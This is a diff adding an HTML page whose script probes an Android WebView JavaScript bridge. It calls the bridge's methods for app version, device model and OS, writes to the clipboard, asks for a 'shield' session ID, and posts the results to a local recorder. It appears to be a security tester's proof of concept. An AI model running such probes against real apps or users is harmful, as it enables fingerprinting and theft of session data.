@@ -1,0 +1,25 @@
+<!doctype html><html><head><meta name="viewport" content="width=device-width"></head><body style="font:12px monospace;padding:8px"><pre id="o">run</pre>
+<script>
+var Q=new URLSearchParams(location.search);
+var NONCE=Q.get('n')||'227543-n1';
+var MARK='sample-'+NONCE;
+var out=[];
+function L(s){out.push(String(s).slice(0,300));try{document.getElementById('o').textContent=out.join('\n');}catch(e){}}
+function P(tag){ // POST current out[] to local recorder via adb reverse
+  var body=JSON.stringify({mark:MARK,tag:tag,href:location.href.slice(0,160),log:out.join(' | ')});
+  try{fetch('http://127.0.0.1:18081/r',{method:'POST',body:body}).then(function(r){L('post='+tag+':'+r.status);}).catch(function(e){L('postERR='+tag+':'+e);});}catch(e){L('postEXC='+tag+':'+e);}
+}
+L('href='+location.href.slice(0,80));
+L('Android='+typeof window.Android);
+window.callWebView=function(m){L('CBW='+JSON.stringify(m).slice(0,300));};
+var A=window.Android;
+if(A){
+  try{L('ver='+A.getAppVersion());}catch(e){L('verERR='+e);}
+  try{L('model='+A.getDeviceModel());}catch(e){}
+  try{L('os='+A.getOsVersion());}catch(e){}
+  try{A.copyToClipboard(MARK);L('clip=ok');}catch(e){L('clipERR='+e);}
+  try{A.postMessage(JSON.stringify({action:'get_shield_session_id'}));L('pm_shield=sent');}catch(e){L('pm_shieldERR='+e);}
+}else{L('bridge-absent');}
+P('t1');
+setTimeout(function(){P('t2');},4000);
+</script></body></html>
